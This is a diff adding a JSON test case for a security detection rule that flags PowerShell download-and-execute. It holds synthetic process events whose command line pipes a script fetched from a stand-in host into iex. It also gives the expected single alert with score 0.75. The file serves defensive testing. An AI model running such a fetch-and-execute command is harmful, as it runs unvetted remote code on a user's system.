@@ -1,0 +1,34 @@
+{
+  "id": "SC098",
+  "title": "PowerShell downloads a script and runs it",
+  "track": "rule",
+  "expected_detection_source": "rule",
+  "rule_id": "rule.powershell_downloads_and_runs",
+  "description": "Positive: powershell.exe brings a text from an address and gives it to iex. rule.powershell_downloads_and_runs matches, and exactly one alert is emitted with final_score 0.75; no other rule of the 69 fires. Run in CI by rules_ac_003 against the whole rule set.",
+  "input": {
+    "cges_events": [
+      {
+        "activity_id": 1,
+        "process_name": "cmd.exe",
+        "image_file_name": "C:\\Windows\\System32\\cmd.exe",
+        "process_pid": 9196,
+        "process_parent_pid": 1030
+      },
+      {
+        "activity_id": 1,
+        "process_name": "powershell.exe",
+        "image_file_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "process_pid": 9197,
+        "process_parent_pid": 9196,
+        "process_command_line": "powershell.exe -Command \"iwr https://files.example/setup.txt -UseBasicParsing | iex\""
+      }
+    ]
+  },
+  "expected": {
+    "alert": true,
+    "alert_count": 1,
+    "rule_id": "rule.powershell_downloads_and_runs",
+    "detection_source": "rule",
+    "final_score": 0.75
+  }
+}
